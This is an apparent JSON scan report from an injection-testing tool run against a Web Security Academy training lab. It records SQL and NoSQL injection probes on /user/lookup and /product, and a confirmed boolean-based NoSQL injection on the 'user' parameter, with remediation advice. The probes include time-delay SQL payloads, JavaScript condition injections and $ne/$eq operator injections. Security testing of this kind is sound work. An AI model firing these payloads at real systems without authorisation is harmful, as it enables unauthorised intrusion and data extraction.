@@ -1,0 +1,539 @@
+{
+ "key": "nosqli-extract-data",
+ "family": "nosql_injection",
+ "started_at": "2026-12-14T21:26:10+0700",
+ "instance": "https://0a7f003a0342284c810ce9c700e60092.web-security-academy.net",
+ "requests": [
+  {
+   "name": "tra_cuu_nguoi_dung",
+   "transaction": {
+    "request": {
+     "method": "GET",
+     "url": "https://0a7f003a0342284c810ce9c700e60092.web-security-academy.net/user/lookup?user=wiener",
+     "headers": {
+      "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+      "Accept-Encoding": "identity",
+      "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+      "Connection": "keep-alive",
+      "Cookie": "session=[che]",
+      "Host": "0a7f003a0342284c810ce9c700e60092.web-security-academy.net"
+     },
+     "body": null
+    },
+    "response": {
+     "status_code": 200,
+     "length": 81,
+     "location": null
+    }
+   },
+   "inputs": [
+    {
+     "input_id": "query:user:1",
+     "testable": true,
+     "suggested": true,
+     "data_type": "string"
+    },
+    {
+     "input_id": "cookie:session:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "header:User-Agent:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    }
+   ],
+   "probes": [
+    {
+     "family": "sql_injection",
+     "input_ids": null,
+     "http": 200,
+     "elapsed_ms": 8490,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 8,
+       "inputs": [
+        {
+         "input_id": "query:user:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /user/lookup?user=wiener",
+         "status_code": 200,
+         "length": 81,
+         "response_time_ms": 1118,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "query:user:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "wiener'",
+         "request_line": "GET /user/lookup?user=wiener%27",
+         "status_code": 200,
+         "length": 58,
+         "response_time_ms": 1041,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.20)"
+        },
+        {
+         "number": 3,
+         "input_id": "query:user:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "wiener' AND '1'='1",
+         "request_line": "GET /user/lookup?user=wiener%27+AND+%271%27%3D%271",
+         "status_code": 200,
+         "length": 58,
+         "response_time_ms": 1156,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.20)"
+        },
+        {
+         "number": 4,
+         "input_id": "query:user:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "wiener' AND '1'='2",
+         "request_line": "GET /user/lookup?user=wiener%27+AND+%271%27%3D%272",
+         "status_code": 200,
+         "length": 58,
+         "response_time_ms": 1033,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.20)"
+        },
+        {
+         "number": 5,
+         "input_id": "query:user:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM pg_sleep(3))||'",
+         "sent_value": "wiener'||(SELECT '' FROM pg_sleep(3))||'",
+         "request_line": "GET /user/lookup?user=wiener%27%7C%7C%28SELECT+%27%27+FROM+pg_sleep%283%29%29%7C%7C%27",
+         "status_code": 200,
+         "length": 58,
+         "response_time_ms": 1089,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.20)"
+        },
+        {
+         "number": 6,
+         "input_id": "query:user:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "sent_value": "wiener'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "request_line": "GET /user/lookup?user=wiener%27%7C%7C%28SELECT+%27%27+FROM+%28SELECT+SLEEP%283%29%29a%29%7C%7C%27",
+         "status_code": 200,
+         "length": 58,
+         "response_time_ms": 1000,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.20)"
+        },
+        {
+         "number": 7,
+         "input_id": "query:user:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'; WAITFOR DELAY '0:0:3'--",
+         "sent_value": "wiener'; WAITFOR DELAY '0:0:3'--",
+         "request_line": "GET /user/lookup?user=wiener%27%3B+WAITFOR+DELAY+%270%3A0%3A3%27--",
+         "status_code": 200,
+         "length": 58,
+         "response_time_ms": 1068,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.20)"
+        },
+        {
+         "number": 8,
+         "input_id": "query:user:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "sent_value": "wiener'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "request_line": "GET /user/lookup?user=wiener%27%7C%7C%28SELECT+CASE+WHEN+dbms_pipe.receive_message%28%27a%27%2C3%29%3E%3D0+THEN+%27%27+END+FROM+dual%29%7C%7C%27",
+         "status_code": 200,
+         "length": 58,
+         "response_time_ms": 970,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.20)"
+        }
+       ],
+       "limitations": []
+      }
+     }
+    },
+    {
+     "family": "nosql_injection",
+     "input_ids": null,
+     "http": 200,
+     "elapsed_ms": 4130,
+     "response": {
+      "status": "success",
+      "findings": [
+       {
+        "weakness": "NoSQL Injection (boolean-based differential)",
+        "cwe": "CWE-943",
+        "severity": "high",
+        "confidence": 0.85,
+        "evidence": [
+         {
+          "location": "probe.request",
+          "description": "Probe #3 (TRUE condition (JavaScript)) on user (query): GET /user/lookup?user=wiener%27+%26%26+1+%26%26+%27x → HTTP 200; baseline HTTP 200."
+         },
+         {
+          "location": "probe.request",
+          "description": "Probe #4 (FALSE condition (JavaScript)) on user (query): GET /user/lookup?user=wiener%27+%26%26+0+%26%26+%27x → HTTP 200; baseline HTTP 200."
+         },
+         {
+          "location": "query.user",
+          "description": "Condition appended to the value: wiener' && 1 && 'x (true) / wiener' && 0 && 'x (false)"
+         },
+         {
+          "location": "probe.confirmation",
+          "description": "Probe #3 (TRUE condition) returned the baseline page (HTTP 200, similarity 1.00); probe #4 (FALSE condition) returned a different page (HTTP 200, similarity 0.25). The injected condition decides the response."
+         }
+        ],
+        "explanation": "A TRUE condition appended to user (query) returned the baseline page and the matching FALSE condition returned a different one, so the injected condition is evaluated by the query engine. No error message was needed to see this.",
+        "recommendation": "Validate the type of every input before building queries (reject objects and arrays where a string is expected), strip or reject keys starting with '$', avoid $where/server-side JavaScript, and use the driver's typed query API (e.g. mongo-sanitize, express-mongo-sanitize, Mongoose strictQuery)."
+       }
+      ],
+      "probe": {
+       "family": "nosql_injection",
+       "request_budget": 12,
+       "requests_used": 4,
+       "inputs": [
+        {
+         "input_id": "query:user:1",
+         "tested": true,
+         "reaction": "Confirmed: TRUE/FALSE pair (JavaScript context)"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "nosql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /user/lookup?user=wiener",
+         "status_code": 200,
+         "length": 81,
+         "response_time_ms": 994,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "query:user:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "wiener'",
+         "request_line": "GET /user/lookup?user=wiener%27",
+         "status_code": 200,
+         "length": 58,
+         "response_time_ms": 1028,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.20)"
+        },
+        {
+         "number": 3,
+         "input_id": "query:user:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "js_true",
+         "payload": "' && 1 && 'x",
+         "sent_value": "wiener' && 1 && 'x",
+         "request_line": "GET /user/lookup?user=wiener%27+%26%26+1+%26%26+%27x",
+         "status_code": 200,
+         "length": 81,
+         "response_time_ms": 1051,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 4,
+         "input_id": "query:user:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "js_false",
+         "payload": "' && 0 && 'x",
+         "sent_value": "wiener' && 0 && 'x",
+         "request_line": "GET /user/lookup?user=wiener%27+%26%26+0+%26%26+%27x",
+         "status_code": 200,
+         "length": 38,
+         "response_time_ms": 1042,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.25)"
+        }
+       ],
+       "limitations": []
+      }
+     }
+    }
+   ]
+  },
+  {
+   "name": "trang_san_pham",
+   "transaction": {
+    "request": {
+     "method": "GET",
+     "url": "https://0a7f003a0342284c810ce9c700e60092.web-security-academy.net/product?productId=1",
+     "headers": {
+      "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+      "Accept-Encoding": "identity",
+      "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+      "Connection": "keep-alive",
+      "Cookie": "session=[che]",
+      "Host": "0a7f003a0342284c810ce9c700e60092.web-security-academy.net"
+     },
+     "body": null
+    },
+    "response": {
+     "status_code": 200,
+     "length": 4084,
+     "location": null
+    }
+   },
+   "inputs": [
+    {
+     "input_id": "query:productId:1",
+     "testable": true,
+     "suggested": true,
+     "data_type": "integer"
+    },
+    {
+     "input_id": "cookie:session:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "header:User-Agent:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    }
+   ],
+   "probes": [
+    {
+     "family": "sql_injection",
+     "input_ids": null,
+     "http": 200,
+     "elapsed_ms": 6275,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 6,
+       "inputs": [
+        {
+         "input_id": "query:productId:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4084,
+         "response_time_ms": 1048,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "GET /product?productId=1%27",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1011,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 3,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "1' AND '1'='1",
+         "request_line": "GET /product?productId=1%27+AND+%271%27%3D%271",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1036,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 4,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "1' AND '1'='2",
+         "request_line": "GET /product?productId=1%27+AND+%271%27%3D%272",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1124,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 5,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_true",
+         "payload": " AND 1=1",
+         "sent_value": "1 AND 1=1",
+         "request_line": "GET /product?productId=1+AND+1%3D1",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1033,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 6,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_false",
+         "payload": " AND 1=2",
+         "sent_value": "1 AND 1=2",
+         "request_line": "GET /product?productId=1+AND+1%3D2",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 995,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        }
+       ],
+       "limitations": []
+      }
+     }
+    },
+    {
+     "family": "nosql_injection",
+     "input_ids": null,
+     "http": 200,
+     "elapsed_ms": 6228,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "nosql_injection",
+       "request_budget": 12,
+       "requests_used": 6,
+       "inputs": [
+        {
+         "input_id": "query:productId:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "nosql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4084,
+         "response_time_ms": 1072,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "query:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "GET /product?productId=1%27",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 979,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 3,
+         "input_id": "query:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "js_true",
+         "payload": "' && 1 && 'x",
+         "sent_value": "1' && 1 && 'x",
+         "request_line": "GET /product?productId=1%27+%26%26+1+%26%26+%27x",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 968,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 4,
+         "input_id": "query:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "js_false",
+         "payload": "' && 0 && 'x",
+         "sent_value": "1' && 0 && 'x",
+         "request_line": "GET /product?productId=1%27+%26%26+0+%26%26+%27x",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1068,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 5,
+         "input_id": "query:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "operator_ne",
+         "payload": "[$ne]",
+         "sent_value": "productId[$ne]=7fc832c3",
+         "request_line": "GET /product?productId%5B%24ne%5D=7fc832c3",
+         "status_code": 400,
+         "length": 30,
+         "response_time_ms": 1058,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 6,
+         "input_id": "query:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "operator_eq",
+         "payload": "[$eq]",
+         "sent_value": "productId[$eq]=7fc832c3",
+         "request_line": "GET /product?productId%5B%24eq%5D=7fc832c3",
+         "status_code": 400,
+         "length": 30,
+         "response_time_ms": 1059,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        }
+       ],
+       "limitations": []
+      }
+     }
+    }
+   ]
+  }
+ ],
+ "finished_at": "2026-12-14T21:26:42+0700",
+ "mode": "mac_dinh"
+}
